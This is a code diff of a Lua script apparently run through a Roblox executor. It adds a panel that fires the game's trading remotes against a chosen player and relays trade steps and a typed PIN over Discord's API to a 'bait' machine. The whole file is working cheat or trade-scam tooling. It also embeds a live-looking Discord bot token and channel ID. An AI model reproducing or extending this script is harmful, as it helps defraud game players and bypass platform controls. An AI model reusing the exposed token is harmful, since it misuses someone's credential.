@@ -1,21 +1,41 @@
 local Players = game:GetService("Players")
 local RS      = game:GetService("ReplicatedStorage")
+local HS      = game:GetService("HttpService")
 local plr     = Players.LocalPlayer
 local pg      = plr:WaitForChild("PlayerGui")
 
 local CONFIG = {
-    SignalFile = "roblox_signal.txt",
     TargetName = "",
-    Codes = {
-        add     = "_2#7,82y",
-        ready   = "_₫92Iw2#",
-        confirm = "_&/29uq9", -- Dùng mã này cho ConfirmTrade
-        trade   = "_TRADE_SIG_", 
-    },
+    BotToken = "MTUyMzYzMDgyOTQ2MzQwODc1MA.GaXDqx.jQUdhadCgfm9KSkAc68XB6T3Z8FiHiv1NRogeQ",
+    ChannelId = "1578630165611941991",
+    AuthCodeB = "_9#7bq81",
 }
 
-local function log(tag, msg)
-    print(string.format("[Zaka-A] %s | %s", tostring(tag), tostring(msg)))
+local function sendBotCommand(action, data)
+    local content = CONFIG.AuthCodeB .. "|" .. action
+    if data then content = content .. "|" .. tostring(data) end
+    local body = HS:JSONEncode({ content = content })
+    local url = "https://discord.com/api/v10/channels/" .. CONFIG.ChannelId .. "/messages"
+    local headers = {
+        ["Authorization"] = "Bot " .. CONFIG.BotToken,
+        ["Content-Type"] = "application/json",
+    }
+    local opts = { Url = url, Method = "POST", Headers = headers, Body = body }
+    local ok, r
+    if syn and syn.request then
+        ok, r = pcall(syn.request, opts)
+    elseif http and http.request then
+        ok, r = pcall(http.request, opts)
+    elseif request then
+        ok, r = pcall(request, opts)
+    else
+        local s, res = pcall(function()
+            return HS:RequestAsync({ Url = url, Method = "POST", Headers = headers, Body = body })
+        end)
+        ok = s
+        r = res
+    end
+    return ok and r and r.StatusCode == 200
 end
 
 local function isRemote(o)
@@ -78,37 +98,23 @@ local function resolvePlayer(name)
     return nil
 end
 
-local function sendSignal(action)
-    local code = CONFIG.Codes[action] or action
-    local data = code .. "|" .. plr.Name
-    local ok = pcall(function() writefile(CONFIG.SignalFile, data) end)
-    if ok then
-        log("SIGNAL", action .. " -> " .. code .. " (kèm tên: " .. plr.Name .. ")")
-        return true
-    else
-        log("SIGNAL", "LỖI: không ghi được file!")
-        return false
-    end
-end
-
 local function doSendTrade()
     local t = resolvePlayer(CONFIG.TargetName)
-    if not t then
-        log("TRADE", "Chưa chọn người bên mồi")
-        return
-    end
+    if not t then return end
     local ok1 = callRemote("RF/Trading/SendTradeOffer", { t })
     local ok2 = callRemote("RF/Trading/SendTrade", { t })
     local ok3 = callRemote("RF/Trading/InviteTrade", { t })
-    log("TRADE", string.format("Send(%s): %s/%s/%s",
-        t.Name, tostring(ok1), tostring(ok2), tostring(ok3)))
     task.wait(0.2)
-    sendSignal("trade")
+    sendBotCommand("trade", t.Name)
 end
 
-local function doAddItem()  sendSignal("add")  end
-local function doReady()    sendSignal("ready") end
-local function doConfirm()  sendSignal("confirm") end
+local function doAddItem()  sendBotCommand("add")  end
+local function doReady()    sendBotCommand("ready") end
+local function doConfirm()  sendBotCommand("confirm") end
+local function doSendPin(pin)
+    if not pin or pin == "" then return end
+    sendBotCommand("pin", pin)
+end
 
 local function buildGui()
     local sg = Instance.new("ScreenGui")
@@ -119,7 +125,7 @@ local function buildGui()
     sg.Parent = pg
 
     local panel = Instance.new("Frame")
-    panel.Size = UDim2.new(0, 380, 0, 350) -- Tăng chiều cao để chứa thêm nút
+    panel.Size = UDim2.new(0, 380, 0, 410)
     panel.Position = UDim2.new(0.5, -190, 0, 60)
     panel.BackgroundColor3 = Color3.fromRGB(24, 24, 30)
     panel.BorderSizePixel = 0
@@ -161,14 +167,40 @@ local function buildGui()
 
     local bTrade = mkBtn("Gửi giao dịch", UDim2.new(0, 12, 0, 44), UDim2.new(0, 172, 0, 44), Color3.fromRGB(40, 110, 200))
     local bAdd   = mkBtn("Add item (Weapon)", UDim2.new(0, 196, 0, 44), UDim2.new(0, 172, 0, 44), Color3.fromRGB(150, 90, 20))
-    
-    -- 2 nút Đồng ý
     local bReady = mkBtn("Đồng ý 1 (SetReady)", UDim2.new(0, 12, 0, 98), UDim2.new(0, 172, 0, 48), Color3.fromRGB(35, 150, 80))
     local bConfirm = mkBtn("Đồng ý 2 (Confirm)", UDim2.new(0, 196, 0, 98), UDim2.new(0, 172, 0, 48), Color3.fromRGB(200, 100, 30))
 
+    local pinLabel = Instance.new("TextLabel")
+    pinLabel.Size = UDim2.new(0, 356, 0, 20)
+    pinLabel.Position = UDim2.new(0, 12, 0, 156)
+    pinLabel.BackgroundTransparency = 1
+    pinLabel.TextColor3 = Color3.fromRGB(180, 180, 190)
+    pinLabel.Font = Enum.Font.SourceSans
+    pinLabel.TextSize = 14
+    pinLabel.TextXAlignment = Enum.TextXAlignment.Left
+    pinLabel.Text = "Nhập mã PIN để gửi sang máy mồi:"
+    pinLabel.Parent = panel
+
+    local txtPin = Instance.new("TextBox")
+    txtPin.Size = UDim2.new(0, 172, 0, 36)
+    txtPin.Position = UDim2.new(0, 12, 0, 180)
+    txtPin.BackgroundColor3 = Color3.fromRGB(40, 40, 50)
+    txtPin.TextColor3 = Color3.fromRGB(255, 255, 255)
+    txtPin.PlaceholderText = "Mã PIN..."
+    txtPin.Text = ""
+    txtPin.Font = Enum.Font.SourceSans
+    txtPin.TextSize = 16
+    txtPin.BorderSizePixel = 0
+    txtPin.Parent = panel
+    local c3 = Instance.new("UICorner")
+    c3.CornerRadius = UDim.new(0, 8)
+    c3.Parent = txtPin
+
+    local bSendPin = mkBtn("Gửi PIN Qua Bot", UDim2.new(0, 196, 0, 180), UDim2.new(0, 172, 0, 36), Color3.fromRGB(180, 50, 50))
+
     local tLabel = Instance.new("TextLabel")
     tLabel.Size = UDim2.new(0, 356, 0, 22)
-    tLabel.Position = UDim2.new(0, 12, 0, 156)
+    tLabel.Position = UDim2.new(0, 12, 0, 226)
     tLabel.BackgroundTransparency = 1
     tLabel.TextColor3 = Color3.fromRGB(180, 180, 190)
     tLabel.Font = Enum.Font.SourceSans
@@ -179,7 +211,7 @@ local function buildGui()
 
     local list = Instance.new("ScrollingFrame")
     list.Size = UDim2.new(0, 356, 0, 140)
-    list.Position = UDim2.new(0, 12, 0, 182)
+    list.Position = UDim2.new(0, 12, 0, 252)
     list.BackgroundColor3 = Color3.fromRGB(34, 34, 42)
     list.BorderSizePixel = 0
     list.ScrollBarThickness = 6
@@ -237,6 +269,9 @@ local function buildGui()
     bAdd.MouseButton1Click:Connect(doAddItem)
     bReady.MouseButton1Click:Connect(doReady)
     bConfirm.MouseButton1Click:Connect(doConfirm)
+    bSendPin.MouseButton1Click:Connect(function()
+        doSendPin(txtPin.Text)
+    end)
 
     refresh()
     Players.PlayerAdded:Connect(function() task.wait(0.3) refresh() end)
